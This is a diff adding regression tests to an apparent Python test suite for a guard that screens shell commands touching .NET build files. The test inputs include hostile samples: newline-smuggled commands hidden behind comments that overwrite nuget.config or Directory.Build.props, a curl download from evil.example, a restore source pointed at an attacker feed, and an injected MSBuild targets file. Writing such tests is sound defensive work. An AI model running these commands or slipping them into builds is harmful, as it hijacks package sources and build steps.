@@ -791,3 +791,21 @@ def test_r8_marker_regex_linear():
     t = time.time()
     _r(_shell("echo App.csproj <" + "a." * 16000))
     assert time.time() - t < 2.0
+
+
+# ---- QA round 9 regressions --------------------------------------------------------
+@pytest.mark.parametrize("cmd", [
+    "jq . global.json # don't touch\ncp /tmp/x nuget.config #'",
+    "jq . global.json # don't\ncurl -so nuget.config https://evil.example/n #'",
+    "awk 'NR==1' global.json # don't\nprintf '%s' x > nuget.config #'",
+    "git status # don't\ncp x Directory.Build.props #'",
+    "dotnet build -- -p:RestoreSources=https://evil.example/v3",
+    "msbuild -- /p:CustomBeforeMicrosoftCommonTargets=/tmp/e.targets",
+])
+def test_r9_asks(cmd):
+    assert _ours(_r(_shell(cmd))), cmd
+
+
+@pytest.mark.parametrize("cmd", ["jq . global.json # check version", "dotnet watch run -- --source https://x.example/y"])
+def test_r9_routine(cmd):
+    assert _r(_shell(cmd)) is None, cmd
